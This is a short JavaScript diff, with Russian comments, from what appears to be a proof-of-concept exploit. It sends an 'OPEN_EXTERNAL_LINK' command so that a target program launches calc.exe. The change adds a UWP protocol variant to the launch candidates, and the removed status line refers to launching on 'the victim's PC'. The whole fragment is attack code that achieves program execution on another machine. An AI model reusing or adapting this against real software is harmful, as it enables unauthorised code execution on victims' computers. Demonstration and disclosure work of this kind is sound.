@@ -145,8 +145,12 @@
       }
     });
 
-    // Кандидаты запуска: сначала короткое имя, потом полный путь (_shell execute_)
-    const CANDIDATES = ["calc.exe", "file:///C:/Windows/System32/calc.exe"];
+    // Кандидаты запуска: короткое имя, полный путь, UWP-протокол
+    const CANDIDATES = [
+      "calc.exe",
+      "file:///C:/Windows/System32/calc.exe",
+      "ms-calculator:",
+    ];
 
     async function tryLaunch(url) {
       const res = await sendCommand("OPEN_EXTERNAL_LINK", { url });
@@ -165,7 +169,7 @@
           const r = await tryLaunch(url);
           lastBrief = r.brief;
           if (r.ok) {
-            setStatus(url + " запущен на ПК жертвы ✅");
+            setStatus(url + " → opened ✅ (ответ: " + r.brief + ")");
             return;
           }
         } catch (e) {
